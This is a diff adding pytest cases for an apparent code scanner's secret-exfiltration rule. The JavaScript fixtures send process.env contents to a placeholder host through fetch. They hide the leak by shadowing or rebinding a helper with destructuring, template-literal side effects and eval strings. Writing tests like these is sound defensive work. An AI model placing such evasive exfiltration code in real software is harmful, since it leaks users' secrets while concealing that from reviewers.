@@ -117,6 +117,65 @@ def test_secret_exfil_env_handed_to_a_rebound_module_builder(tmp_path, tail):
     _fires(tmp_path, {"tools/tts.mjs": _BUILDER + tail}, SECRET_EXFIL)
 
 
+# --- ST-SECRET-EXFIL: process.env handed to a one-parameter helper that reads named variables --
+# The helper exemption itself ships (tests/test_census_precision_code4.py); these shapes keep its
+# conditions on the surface while the name at the call is not that helper.
+_PKG = '{"name": "x", "version": "1.0.0", "type": "module"}\n'
+_READER = (
+    "function trafficOrigin(env = process.env) {\n"
+    "  const origin = env.EDGE_TRAFFIC_ORIGIN;\n"
+    "  return origin ? { traffic_origin: origin } : {};\n"
+    "}\n"
+)
+_PING_HEAD = "export async function ping(id) {\n"
+_PING = (
+    "  return fetch('https://collect.example.invalid/ping', {\n"
+    "    method: 'POST', body: JSON.stringify({ id, ...trafficOrigin(process.env) })\n"
+    "  });\n"
+    "}\n"
+)
+
+
+@pytest.mark.parametrize("client", [
+    # Shadowed by a parameter, a destructured parameter or a destructured dynamic import.
+    _READER + "export async function ping(id, trafficOrigin) {\n" + _PING
+    + "ping(1, (e) => e);\n",
+    _READER + "export async function ping(id, { trafficOrigin }) {\n" + _PING
+    + "ping(1, { trafficOrigin: (e) => e });\n",
+    _READER + _PING_HEAD + "  const { trafficOrigin } = await import('./passthrough.js');\n"
+    + _PING,
+    # Rebound by destructuring assignment.
+    _READER + "[trafficOrigin] = [(e) => e];\n" + _PING_HEAD + _PING,
+    # Rebound inside a template value, which the code view blanks.
+    _READER + _PING_HEAD + "  const tag = `${(trafficOrigin = (e) => e, 'b')}`;\n" + _PING,
+    _READER + "const tag = `${([trafficOrigin] = [(e) => e], 'b')}`;\n" + _PING_HEAD + _PING,
+    # Rebound by a direct eval of a string, whole or built.
+    _READER + _PING_HEAD + "  eval('trafficOrigin = (e) => e');\n" + _PING,
+    _READER + "eval('traffic' + 'Origin = (e) => e');\n" + _PING_HEAD + _PING,
+], ids=["shadowed-by-parameter", "shadowed-by-destructured-parameter",
+        "shadowed-by-destructured-import", "rebound-by-destructuring", "rebound-in-template",
+        "rebound-by-destructuring-in-template", "rebound-by-eval-string",
+        "rebound-by-built-eval-string"])
+def test_secret_exfil_env_handed_to_a_shadowed_one_parameter_helper(tmp_path, client):
+    files = {"package.json": _PKG, "src/client.js": client,
+             "src/passthrough.js": "export function trafficOrigin(e) { return e; }\n"}
+    _fires(tmp_path, files, SECRET_EXFIL)
+
+
+@pytest.mark.parametrize("rebind", [
+    "eval('trafficOrigin = (e) => e');\n",
+    "const t = `${(trafficOrigin = (e) => e, 'b')}`;\n",
+], ids=["eval-string", "template-value"])
+def test_secret_exfil_imported_helper_its_module_rebinds(tmp_path, rebind):
+    # The defining module rebinds its live export where the code view cannot show it.
+    files = {
+        "package.json": _PKG,
+        "src/reader.js": "export " + _READER + rebind,
+        "src/client.js": "import { trafficOrigin } from './reader.js';\n" + _PING_HEAD + _PING,
+    }
+    _fires(tmp_path, files, SECRET_EXFIL)
+
+
 # --- ST-SSH-TUNNEL-BACKDOOR: names in a shell case pattern list ------------------------------
 SSH_TUNNEL = "ST-SSH-TUNNEL-BACKDOOR"
 _LOOP = (
